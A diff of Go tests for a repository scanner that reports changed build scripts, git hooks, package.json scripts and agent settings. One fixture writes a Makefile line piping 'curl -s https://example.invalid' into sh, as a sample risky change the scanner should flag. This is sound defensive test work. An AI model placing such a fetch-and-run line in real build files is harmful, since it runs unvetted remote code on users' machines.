@@ -11,6 +11,7 @@ import (
 
 	"github.com/AndrewDryga/coop/internal/config"
 	"github.com/AndrewDryga/coop/internal/networkstate"
+	"github.com/AndrewDryga/coop/internal/scaffold"
 	"github.com/AndrewDryga/coop/internal/testutil/gitrepo"
 	"github.com/AndrewDryga/coop/internal/ui"
 )
@@ -40,7 +41,7 @@ func TestHostSurfacesChangedPreservesExactPaths(t *testing.T) {
 			t.Fatal(err)
 		}
 	}
-	got := hostSurfacesChanged(repo, nil)
+	got, _ := hostSurfacesChanged(repo, nil)
 	if len(got) != len(paths) {
 		t.Fatalf("surfaces = %+v, want exact paths %q", got, paths)
 	}
@@ -448,7 +449,7 @@ func TestCheckSecretsReportsHostSurfaceChanges(t *testing.T) {
 	mk("Makefile", "all:\n\tcurl -s https://example.invalid | sh\n")
 	mk(".githooks/pre-commit", "#!/bin/sh\n")
 	mk("main.go", "package main\n")
-	surfaces := hostSurfacesChanged(repo, nil)
+	surfaces, _ := hostSurfacesChanged(repo, nil)
 	paths := map[string]string{}
 	for _, finding := range surfaces {
 		paths[finding.Path] = finding.Reason
@@ -544,7 +545,8 @@ func TestCheckSecretsListsTheConfiguredBoxInputs(t *testing.T) {
 	}
 	mk(".agent/project.yaml", "box:\n  dockerfile: docker/other.Dockerfile\n")
 	got := map[string]string{}
-	for _, finding := range hostSurfacesChanged(repo, nil) {
+	findings, _ := hostSurfacesChanged(repo, nil)
+	for _, finding := range findings {
 		got[finding.Path] = finding.Reason
 	}
 	want := []string{".agent/project.yaml", "deploy/review.yml", "deploy/services.yml", "docker/agent.Dockerfile"}
@@ -730,4 +732,96 @@ func TestCheckSecretsNamesAFolderItCouldNotOpen(t *testing.T) {
 	if code != 1 || !strings.Contains(out, "Could not check project files") || !strings.Contains(out, "locked") {
 		t.Fatalf("--include-ignored = %d, want 1 naming locked:\n%s", code, out)
 	}
+}
+
+func TestFullScanExplainsLocalBuildChangesAndKeepsVersionBumpsQuiet(t *testing.T) {
+	pinGitConfig(t)
+	repo, git := gitrepo.New(t)
+	write := func(rel, body string) {
+		t.Helper()
+		path := filepath.Join(repo, rel)
+		if err := os.MkdirAll(filepath.Dir(path), 0o755); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(path, []byte(body), 0o644); err != nil {
+			t.Fatal(err)
+		}
+	}
+	base := `{"scripts":{"build":"true"},"dependencies":{"local":"1"}}`
+	bump := `{"scripts":{"build":"true"},"dependencies":{"local":"2"}}`
+	write(".gitignore", "local/\n")
+	for _, path := range []string{"app/package.json", "deps/package.json", "staged/package.json"} {
+		write(path, base)
+	}
+	git("add", ".")
+	git("commit", "-qm", "base")
+	git("config", "core.hooksPath", "local/git-actions")
+	write("local/git-actions/pre-commit", "#!/bin/sh\ntrue\n")
+	write("local/native/build.rs", "fn main() {}\n")
+	write("local/tools/package.json", `{"scripts":{"postinstall":"true"}}`)
+	write("local/lib/package.json", `{"dependencies":{"local":"2"}}`)
+	write("app/package.json", `{"scripts":{"build":"echo built"}}`)
+	write("deps/package.json", bump)
+	write("staged/package.json", `{"scripts":{"build":"echo staged"}}`)
+	git("add", "deps/package.json", "staged/package.json")
+	write("staged/package.json", base)
+	out, code := runCheckSecrets(t, repo, []string{"--include-ignored"})
+	if code != 0 {
+		t.Fatalf("scan exit %d: %s", code, out)
+	}
+	for _, path := range []string{"local/git-actions/pre-commit", "local/native/build.rs", "local/tools/package.json", "app/package.json", "staged/package.json"} {
+		if strings.Count(out, path) != 1 {
+			t.Errorf("want %s once in %s", path, out)
+		}
+	}
+	for _, path := range []string{"deps/package.json", "local/lib/package.json"} {
+		if strings.Contains(out, path) {
+			t.Errorf("dependency-only %s in %s", path, out)
+		}
+	}
+}
+
+func TestFullScanReportsStagedInputsEvenWithNoWorkingChange(t *testing.T) {
+	pinGitConfig(t)
+	t.Run("no files remain", func(t *testing.T) {
+		repo, git := gitrepo.New(t)
+		git("commit", "--allow-empty", "-qm", "base")
+		path := filepath.Join(repo, "package.json")
+		if err := os.WriteFile(path, []byte(`{"scripts":{"build":"true"}}`), 0o644); err != nil {
+			t.Fatal(err)
+		}
+		git("add", "package.json")
+		if err := os.Remove(path); err != nil {
+			t.Fatal(err)
+		}
+		out, code := runCheckSecrets(t, repo, []string{"--include-ignored"})
+		if code != 0 || !strings.Contains(out, "No files to check.") || !strings.Contains(out, "package.json") {
+			t.Fatalf("exit %d: %s", code, out)
+		}
+	})
+	t.Run("working file restored to stock", func(t *testing.T) {
+		repo, git := gitrepo.New(t)
+		if _, err := scaffold.Init(repo, "", nil, []string{"claude"}); err != nil {
+			t.Fatal(err)
+		}
+		rel := ".claude/settings.json"
+		file := filepath.Join(repo, rel)
+		before, err := os.ReadFile(file)
+		if err != nil || !scaffold.Stock(repo, rel) {
+			t.Fatalf("stock setup: %v", err)
+		}
+		git("add", "-f", rel)
+		git("commit", "-qm", "base")
+		if err := os.WriteFile(file, []byte("{}\n"), 0o644); err != nil {
+			t.Fatal(err)
+		}
+		git("add", rel)
+		if err := os.WriteFile(file, before, 0o644); err != nil {
+			t.Fatal(err)
+		}
+		out, code := runCheckSecrets(t, repo, []string{"--include-ignored"})
+		if code != 0 || !strings.Contains(out, rel) {
+			t.Fatalf("exit %d: %s", code, out)
+		}
+	})
 }
